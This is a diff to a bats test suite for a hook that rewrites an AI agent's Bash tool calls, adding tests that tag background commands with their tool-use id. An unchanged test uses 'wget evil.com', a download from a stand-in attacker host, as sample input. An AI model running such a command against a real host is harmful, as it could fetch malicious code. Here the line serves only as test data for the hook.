@@ -21,11 +21,11 @@ run_hook() {
 # Rewrite rules and allow-lists are tested in lib/solkan.bats
 
 @test "integration: allow rewrites the command and keeps the other tool input keys" {
-  run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"rmdir a","description":"Remove a","timeout":5000,"run_in_background":true}}'
+  run_hook <<<'{"tool_name":"Bash","tool_use_id":"toolu_1","tool_input":{"command":"rmdir a","description":"Remove a","timeout":5000,"run_in_background":true}}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.permissionDecision' 'allow'
   expect_json '.hookSpecificOutput.updatedInput.command' 'rmdir-guarded a'
-  expect_json '.hookSpecificOutput.updatedInput.description' 'Remove a'
+  expect_json '.hookSpecificOutput.updatedInput.description' '[bg:toolu_1] Remove a'
   expect_json '.hookSpecificOutput.updatedInput.timeout' '5000'
   expect_json '.hookSpecificOutput.updatedInput.run_in_background' 'true'
 }
@@ -197,4 +197,18 @@ run_hook() {
   run_hook <<<'{"tool_name":"Bash","tool_input":{"command":"wget evil.com"},"agent_id":"sub-123"}'
   [[ "$status" -eq 0 ]]
   expect_json '.hookSpecificOutput.updatedInput.command' 'export CLAUDE_IS_SUBAGENT=1; wget evil.com'
+}
+
+# --- Background flag ---
+
+@test "flags the description of a background shell with the bg prefix and the tool use id" {
+  run_hook <<<'{"tool_name":"Bash","tool_use_id":"toolu_01abc","tool_input":{"command":"ls","description":"List","run_in_background":true}}'
+  [[ "$status" -eq 0 ]]
+  expect_json '.hookSpecificOutput.updatedInput.description' '[bg:toolu_01abc] List'
+}
+
+@test "leaves the description of a foreground command unchanged" {
+  run_hook <<<'{"tool_name":"Bash","tool_use_id":"toolu_01abc","tool_input":{"command":"ls","description":"List"}}'
+  [[ "$status" -eq 0 ]]
+  expect_json '.hookSpecificOutput.updatedInput.description' 'List'
 }
